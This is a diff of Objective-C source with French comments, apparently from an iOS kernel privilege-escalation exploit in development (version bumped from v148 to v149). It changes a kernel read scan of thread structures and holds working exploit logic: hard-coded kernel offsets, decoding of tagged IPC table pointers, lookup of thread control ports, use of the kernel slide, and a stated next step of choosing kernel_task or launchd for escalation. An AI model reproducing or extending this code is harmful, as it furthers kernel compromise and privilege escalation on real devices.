@@ -1660,7 +1660,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v148: B1b -- MESURE PURE: les offsets du thread, par NOTRE PROPRE thread.
+    // v149: B1b -- MESURE PURE: les offsets du thread, par NOTRE PROPRE thread.
     //
     // MESURE v145 (tranche 1, SpringBoard) : task_threads = 0x328.  Verification
     // par invariant : le champ a task+0x328 vaut q, et *(q + 8) == task + 0x328.
@@ -1678,7 +1678,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     //
     // KRW_THREAD_CHUNK absent : test direct de thread+0x418 (table d'un autre
     // build) puis marche avant/arriere.
-    // KRW_THREAD_CHUNK=0..4 : scan du thread par tranches de 0x160.
+    // KRW_THREAD_CHUNK=0..4 : scan du thread par tranches de 0x140 (20 lectures
+    // de 16 octets, sans trou entre tranches).
     //
     // Aucune ecriture noyau.  Chaque adresse est verifiee canonique avant
     // lecture.
@@ -1699,7 +1700,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const uint64_t kThreadLink = 0x418;    // table d'un autre build, a verifier
     const uint64_t kThreadPort = 0x460;    // table d'un autre build, a verifier
 
-    // v148 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
+    // v149 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
         objectForKey:@"KRW_THREAD_CHUNK"];
@@ -1712,7 +1713,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         if (v & kSign39) v |= ~kVA39;
         return v;
     };
-    // v148 : la table IPC est un pointeur ETIQUETE (SMR).  Mesure v146a :
+    // v149 : la table IPC est un pointeur ETIQUETE (SMR).  Mesure v146a :
     // *(space+0x48) = 0xffffffde1ef1a019 -> les 5 bits bas sont une etiquette,
     // pas une adresse.  Le moteur duo applique RCDecodeSMRPointer ; on reprend
     // exactement sa regle (signe mis : on efface 0x1f ; signe absent : on
@@ -1738,7 +1739,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v148 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
+            @"B1b_SYNC v149 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, chunk]];
 
         // ===== S1: notre tache -> notre espace IPC -> notre port de thread =====
@@ -1788,7 +1789,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             @"ie_object=%#llx ie_bits=%#x ie_next=%#x ie_hash=%#x ie_index=%#x ops=%d",
             task, space, table, (unsigned)selfThreadName, index, entryAddr,
             port, ieBits, ieNext, ieHash, ieIndex, b1bOps]];
-        // v148 : ie_index vaut 0 sur cette entree (mesure v147a), ce n'est donc
+        // v149 : ie_index vaut 0 sur cette entree (mesure v147a), ce n'est donc
         // PAS un garde fiable.  On verifie a la place que l'entree est vivante
         // (bit 0x10000, comme le moteur duo) et que le port est bien un port de
         // controle de thread (IKOT_THREAD_CONTROL = 13 dans le bas d'io_bits).
@@ -1903,14 +1904,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         @"S2_LINK418 thread+%#llx ILLISIBLE", kThreadLink]];
                 }
             } else {
-                uint64_t base = thread + (uint64_t)chunk * 0x160;
+                uint64_t base = thread + (uint64_t)chunk * 0x140;
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S2_SCAN chunk=%ld base=%#llx (thread+%#llx) ops=%d",
-                    chunk, base, (uint64_t)chunk * 0x160, b1bOps]];
+                    chunk, base, (uint64_t)chunk * 0x140, b1bOps]];
                 uint64_t words[50];
                 uint64_t wordAddr[50];
                 int nWord = 0;
-                for (int r = 0; r < 22 && b1bOps < B1B_BUDGET - 18; r++) {
+                for (int r = 0; r < 20 && b1bOps < B1B_BUDGET - 12; r++) {
                     uint64_t addr = base + (uint64_t)r * 16;
                     if (!safe(addr)) continue;
                     uint64_t pair[2] = {0, 0};
@@ -2058,7 +2059,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v148: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v149: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
